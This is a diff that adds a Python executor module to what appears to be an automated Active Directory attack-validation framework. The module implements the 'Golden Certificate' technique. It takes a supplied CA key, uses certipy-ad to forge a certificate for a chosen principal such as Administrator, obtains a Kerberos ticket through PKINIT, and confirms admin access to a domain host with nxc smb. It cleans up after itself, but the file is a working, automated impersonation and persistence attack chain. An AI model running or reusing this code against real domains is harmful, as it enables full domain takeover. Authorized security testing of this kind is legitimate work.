@@ -1,0 +1,138 @@
+"""GOLDEN-CERT: forge a domain certificate with an operator-supplied CA key.
+
+The CA PFX is an out-of-band prerequisite and remains operator-owned. Only the
+freshly forged PFX and its Kerberos cache are created here; both are destroyed
+on every path. A successful forge command is never proof: PKINIT and an exact
+principal-bound ticket login with admin rights must both succeed.
+"""
+from __future__ import annotations
+
+import re
+import tempfile
+from pathlib import Path
+
+from .. import netresolve, proof, states
+from ..recommend import ParamSpec, values
+from .adcs_esc1 import _RE_AUTH_OK, _RE_CCACHE
+from .base import ValidationExecutor, StepRecord, redact_argv
+from .forge_common import _reauth_identity_ok, _shred
+
+
+_SID = re.compile(r"^S-1-5-21-\d+-\d+-\d+-\d+$")
+
+
+class GoldenCertExecutor(ValidationExecutor):
+    technique = "GOLDEN-CERT"
+    technique_class = "adcs"
+    terminal_kind = "authn_success"
+    mutating = False
+    verified_recipe = True
+    pre = frozenset({states.S0_USER_CREDS})
+    eff = frozenset({states.S_PERSISTENCE})
+    recipe_ref = ("GOAD-verified CA key backup -> certipy-ad forge -ca-pfx "
+                  "-upn -sid -crl ldap:/// -> certipy-ad auth -> "
+                  "nxc smb --use-kcache (principal-bound Pwn3d)")
+
+    def param_specs(self, ctx, finding):
+        e = finding.entity or {}
+        return [
+            ParamSpec("forged_user", "free", "UPN of the principal to forge.",
+                      e.get("forged_user") or "Administrator", "Must match the target SID."),
+            ParamSpec("user_sid", "free", "Full SID of the forged principal.",
+                      e.get("user_sid") or "", "A full user SID binds the certificate to the identity."),
+            ParamSpec("reauth_target", "target_host", "Domain host for ticket-backed admin proof.",
+                      e.get("reauth_target") or finding.host or ctx.config.dc_ip,
+                      "The forged certificate must provide admin access to this host."),
+        ]
+
+    def target_identity(self, ctx, finding, params):
+        return ctx.config.resolve_target_identity(values(params)["reauth_target"])
+
+    def steps_preview(self, ctx, finding, params):
+        v = values(params)
+        return [
+            f"certipy-ad forge -ca-pfx *** -upn {v['forged_user']}@{ctx.config.domain} "
+            f"-sid {v['user_sid']} -crl ldap:///",
+            "certipy-ad auth -pfx *** -dc-ip <DC> (PKINIT)",
+            f"nxc smb {v['reauth_target']} --use-kcache (principal-bound Pwn3d terminal)",
+        ]
+
+    def execute(self, ctx, finding, params):
+        cfg, v = ctx.config, values(params)
+        steps, errors = [], []
+        gate = {"classifier": "not_required", "op": None}
+        ca_pfx = getattr(cfg, "ca_pfx_path", None)
+        if not ca_pfx or not Path(ca_pfx).is_file():
+            errors.append("ca_key_unavailable")
+            return self._artifact(steps, gate, None, False, errors)
+        if not _SID.fullmatch(v["user_sid"]):
+            errors.append("invalid_user_sid")
+            return self._artifact(steps, gate, None, False, errors)
+
+        forged_user = v["forged_user"].split("@", 1)[0]
+        upn = (v["forged_user"] if "@" in v["forged_user"]
+               else f"{forged_user}@{cfg.domain}")
+        Path(ctx.output_dir).mkdir(parents=True, exist_ok=True)
+        with tempfile.TemporaryDirectory(prefix="golden-cert-", dir=ctx.output_dir) as scratch:
+            folder = Path(scratch)
+            forged_pfx = folder / "forged.pfx"
+            forge_argv = ["certipy-ad", "forge", "-ca-pfx", ca_pfx, "-upn", upn,
+                          "-sid", v["user_sid"], "-crl", "ldap:///",
+                          "-out", forged_pfx.name]
+            try:
+                res = ctx.runner.run(forge_argv, timeout=cfg.tool_timeout_s,
+                                     cwd=scratch, env={"KRB5CCNAME": None})
+                forged = (res.returncode == 0 and not res.timed_out and not res.error
+                          and forged_pfx.is_file())
+                steps.append(StepRecord("forge", forged, redact_argv(forge_argv), res.returncode))
+                if not forged:
+                    errors.append("forge_failed")
+                    return self._artifact(steps, gate, None, False, errors)
+
+                auth_argv = ["certipy-ad", "auth", "-pfx", str(forged_pfx),
+                             "-dc-ip", cfg.dc_ip]
+                res = ctx.runner.run(auth_argv, timeout=cfg.tool_timeout_s,
+                                     cwd=scratch, env={"KRB5CCNAME": None})
+                out = (res.stdout or "") + (res.stderr or "")
+                match = _RE_CCACHE.search(out)
+                # Ignore paths outside our isolated directory, including a stale
+                # cache reported by a tool or injected through the environment.
+                cache = folder / Path(match.group(1)).name if match else None
+                authenticated = (res.returncode == 0 and bool(_RE_AUTH_OK.search(out))
+                                 and cache is not None and cache.is_file()
+                                 and forged_user.casefold() in out.casefold())
+                steps.append(StepRecord("pkinit", authenticated,
+                                        redact_argv(auth_argv), res.returncode))
+                if not authenticated:
+                    errors.append("pkinit_failed")
+                    return self._artifact(steps, gate, None, False, errors)
+
+                access_argv = ["nxc", "smb", v["reauth_target"], "--use-kcache",
+                               *netresolve.nxc_kerberos_flags(cfg)]
+                res = ctx.runner.run(access_argv, timeout=cfg.tool_timeout_s,
+                                     env={"KRB5CCNAME": str(cache)}, cwd=scratch)
+                access = (res.returncode == 0 and
+                          _reauth_identity_ok(res.stdout or "", forged_user))
+                steps.append(StepRecord("ticket_admin_access", access,
+                                        redact_argv(access_argv), res.returncode))
+                if not access:
+                    errors.append("ticket_admin_access_failed")
+                terminal = proof.build_terminal_fact(
+                    self.terminal_kind, ok=access, impersonated=upn,
+                    predicate=(f"forged a certificate for {upn} with the CA key, "
+                               f"obtained a PKINIT ticket, and authenticated as admin to "
+                               f"{v['reauth_target']} through that ticket"),
+                    proof_token=proof.proof_token(self.technique, cfg.domain, upn,
+                                                  v["reauth_target"], "authn_success"),
+                    extra={"forged_user": upn})
+                return self._artifact(steps, gate, terminal, access, errors)
+            finally:
+                _shred(folder)
+
+    @staticmethod
+    def _artifact(steps, gate, terminal, complete, errors):
+        return {"steps": [s.as_step() for s in steps], "gate": gate,
+                "mutation": {"applied": False,
+                             "rollback": {"performed": False, "verified": True,
+                                          "method": None}},
+                "terminal_fact": terminal, "complete": complete, "errors": errors}
